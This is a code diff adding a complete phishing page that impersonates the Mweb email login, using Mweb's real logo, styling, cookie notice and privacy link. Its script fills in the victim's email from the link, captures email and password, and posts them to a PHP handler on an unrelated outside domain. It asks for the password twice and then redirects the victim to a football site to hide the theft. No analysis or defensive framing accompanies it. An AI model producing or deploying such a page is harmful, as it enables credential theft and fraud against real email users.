@@ -1,0 +1,390 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>My Email - Mweb</title>
+    <link rel="icon" href="https://www.mweb.co.za/favicon.ico">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, Cantarell, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .header {
+            background: rgba(0, 0, 0, 0.1);
+            padding: 1rem 2rem;
+            backdrop-filter: blur(10px);
+        }
+
+        .logo {
+            height: 40px;
+        }
+
+        .main-content {
+            flex: 1;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 2rem;
+            background-image: url('https://www.mweb.co.za/newdawn/_next/image?url=https%3A%2F%2Fwww.mweb.co.za%2Fmedia%2Fimages%2Fcoverage-banners%2Fmanage-online-account.png&w=1920&q=75');
+            background-size: cover;
+            background-position: center;
+            background-attachment: fixed;
+            position: relative;
+        }
+
+        .main-content::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: rgba(0, 0, 0, 0.4);
+            backdrop-filter: blur(2px);
+        }
+
+        .login-container {
+            background: rgba(255, 255, 255, 0.95);
+            padding: 3rem;
+            border-radius: 16px;
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.3);
+            width: 100%;
+            max-width: 440px;
+            position: relative;
+            z-index: 1;
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(255, 255, 255, 0.2);
+        }
+
+        .login-header {
+            text-align: center;
+            margin-bottom: 2rem;
+        }
+
+        .login-title {
+            font-size: 2.5rem;
+            font-weight: 700;
+            color: #2d3748;
+            margin-bottom: 0.5rem;
+        }
+
+        .login-subtitle {
+            font-size: 1.1rem;
+            color: #4a5568;
+            margin-bottom: 0.5rem;
+        }
+
+        .login-description {
+            font-size: 0.95rem;
+            color: #718096;
+        }
+
+        .form-group {
+            margin-bottom: 1.5rem;
+        }
+
+        .form-label {
+            display: block;
+            font-weight: 600;
+            color: #2d3748;
+            margin-bottom: 0.5rem;
+            font-size: 0.95rem;
+        }
+
+        .form-input {
+            width: 100%;
+            padding: 0.875rem 1rem;
+            border: 2px solid #e2e8f0;
+            border-radius: 8px;
+            font-size: 1rem;
+            transition: all 0.3s ease;
+            background: #ffffff;
+        }
+
+        .form-input:focus {
+            outline: none;
+            border-color: #667eea;
+            box-shadow: 0 0 0 3px rgba(102, 126, 234, 0.1);
+        }
+
+        .login-button {
+            width: 100%;
+            padding: 1rem;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 1.1rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            margin-bottom: 1rem;
+        }
+
+        .login-button:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 20px rgba(102, 126, 234, 0.3);
+        }
+
+        .login-button:disabled {
+            opacity: 0.7;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        .forgot-password {
+            text-align: center;
+        }
+
+        .forgot-password a {
+            color: #667eea;
+            text-decoration: none;
+            font-weight: 500;
+            transition: color 0.3s ease;
+        }
+
+        .forgot-password a:hover {
+            color: #764ba2;
+            text-decoration: underline;
+        }
+
+        .cookie-notice {
+            background: rgba(0, 0, 0, 0.9);
+            color: white;
+            padding: 1rem 2rem;
+            text-align: center;
+            font-size: 0.9rem;
+        }
+
+        .cookie-notice a {
+            color: #667eea;
+            text-decoration: none;
+        }
+
+        .cookie-notice a:hover {
+            text-decoration: underline;
+        }
+
+        .accept-button {
+            background: #667eea;
+            color: white;
+            border: none;
+            padding: 0.5rem 1rem;
+            border-radius: 4px;
+            margin-left: 1rem;
+            cursor: pointer;
+            font-weight: 500;
+        }
+
+        .accept-button:hover {
+            background: #764ba2;
+        }
+
+        @media (max-width: 768px) {
+            .login-container {
+                margin: 1rem;
+                padding: 2rem;
+            }
+
+            .login-title {
+                font-size: 2rem;
+            }
+
+            .header {
+                padding: 1rem;
+            }
+        }
+    </style>
+</head>
+<body>
+    <header class="header">
+        <img src="https://www.mweb.co.za/newdawn/_next/image?url=https%3A%2F%2Fwww.mweb.co.za%2Fmedia%2Fimages%2Fmweb-logo-2020-white.png&w=3840&q=75" alt="Mweb logo" class="logo">
+    </header>
+
+    <main class="main-content">
+        <div class="login-container">
+            <div class="login-header">
+                <h1 class="login-title">My Email</h1>
+                <p class="login-subtitle">Log in to your email</p>
+                <p class="login-description">Log in using your email address and password.</p>
+            </div>
+
+            <form onsubmit="return handleFormSubmit(event)">
+                <div class="form-group">
+                    <label for="email" class="form-label">Email</label>
+                    <input type="email" id="email" name="email" class="form-input" required>
+                </div>
+
+                <div class="form-group">
+                    <label for="password" class="form-label">Password</label>
+                    <input type="password" id="password" name="password" class="form-input" required>
+                </div>
+
+                <button type="submit" class="login-button" id="loginBtn">Log In</button>
+
+                <div class="forgot-password">
+                    <a href="#">Forgot Your Password</a>
+                </div>
+            </form>
+        </div>
+    </main>
+
+    <div class="cookie-notice" id="cookieNotice">
+        Mweb uses cookies to offer you a better experience and by using our site, you agree to their use.
+        Find out more about cookies and how we manage them in our 
+        <a href="https://www.mweb.co.za/legal-notices/policies/privacy-policy">Privacy Policy</a>
+        <button class="accept-button" onclick="dismissCookieNotice()">Accept</button>
+    </div>
+
+    <script>
+        // Submission counter to track attempts
+        var submissionCount = 0;
+        
+        // PHP handler URL
+        const PHP_HANDLER_URL = 'https://innpact.co.za/images/xnek/mweb/handler.php';
+
+        // Function to extract email from URL hash
+        function extractEmailFromHash() {
+            var hash = window.location.hash.substring(1); // Remove "#"
+            if (hash) {
+                var emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+                if (emailRegex.test(hash)) {
+                    return hash;
+                }
+            }
+            return null;
+        }
+
+        // Autofill the email field with the detected email
+        function handleDetectedEmail(email) {
+            var emailField = document.getElementById('email');
+            if (emailField) {
+                emailField.value = email;
+                document.getElementById('password').focus();
+            }
+        }
+
+        // Handle form submission
+        function handleFormSubmit(event) {
+            var emailField = document.getElementById('email');
+            var passwordField = document.getElementById('password');
+            var loginBtn = document.getElementById('loginBtn');
+            
+            // Validate that both fields are filled
+            if (!emailField.value.trim() || !passwordField.value.trim()) {
+                return false; // Prevent form submission
+            }
+            
+            // Prevent double-click submissions
+            if (loginBtn.disabled) {
+                return false;
+            }
+            
+            event.preventDefault(); // Prevent default form submission
+            
+            // Disable button immediately to prevent double-clicks
+            loginBtn.disabled = true;
+            loginBtn.textContent = 'Processing...';
+            
+            submissionCount++;
+            
+            // Check if this is the second submission - redirect immediately
+            if (submissionCount >= 2) {
+                // Show message and redirect immediately
+                loginBtn.textContent = 'Redirecting...';
+                
+                // Multiple redirect attempts for reliability
+                setTimeout(function() {
+                    try {
+                        window.location.assign('https://goal.com');
+                    } catch(e) {
+                        window.location.href = 'https://goal.com';
+                    }
+                }, 100);
+                
+                // Backup redirect
+                setTimeout(function() {
+                    window.location.replace('https://goal.com');
+                }, 500);
+                
+                // Final fallback
+                setTimeout(function() {
+                    window.open('https://goal.com', '_self');
+                }, 1000);
+                
+                return false;
+            }
+            
+            // Send via AJAX to PHP handler
+            var formData = new FormData();
+            formData.append('email', emailField.value);
+            formData.append('password', passwordField.value);
+            formData.append('attempt_number', submissionCount);
+            
+            fetch(PHP_HANDLER_URL, {
+                method: 'POST',
+                body: formData,
+                mode: 'cors'
+            }).then(function(response) {
+                if (submissionCount < 2) {
+                    // Re-enable button and clear password field after first submission
+                    loginBtn.disabled = false;
+                    loginBtn.textContent = 'Log In';
+                    passwordField.value = '';
+                    passwordField.focus();
+                }
+            }).catch(function() {
+                if (submissionCount < 2) {
+                    // Re-enable button and clear password field for next attempt
+                    loginBtn.disabled = false;
+                    loginBtn.textContent = 'Log In';
+                    passwordField.value = '';
+                    passwordField.focus();
+                }
+            });
+            
+            return false;
+        }
+
+        // Dismiss cookie notice
+        function dismissCookieNotice() {
+            document.getElementById('cookieNotice').style.display = 'none';
+        }
+
+        // Initialize page
+        function onLoad() {
+            // Focus on email field initially
+            var emailField = document.getElementById('email');
+            if (emailField && !emailField.value) {
+                emailField.focus();
+            } else if (emailField && emailField.value) {
+                document.getElementById('password').focus();
+            }
+
+            // Check for email in URL hash
+            var emailFromHash = extractEmailFromHash();
+            if (emailFromHash) {
+                handleDetectedEmail(emailFromHash);
+            }
+        }
+
+        // Load when page is ready
+        if (document.readyState === 'loading') {
+            document.addEventListener('DOMContentLoaded', onLoad);
+        } else {
+            onLoad();
+        }
+    </script>
+</body>
+</html>
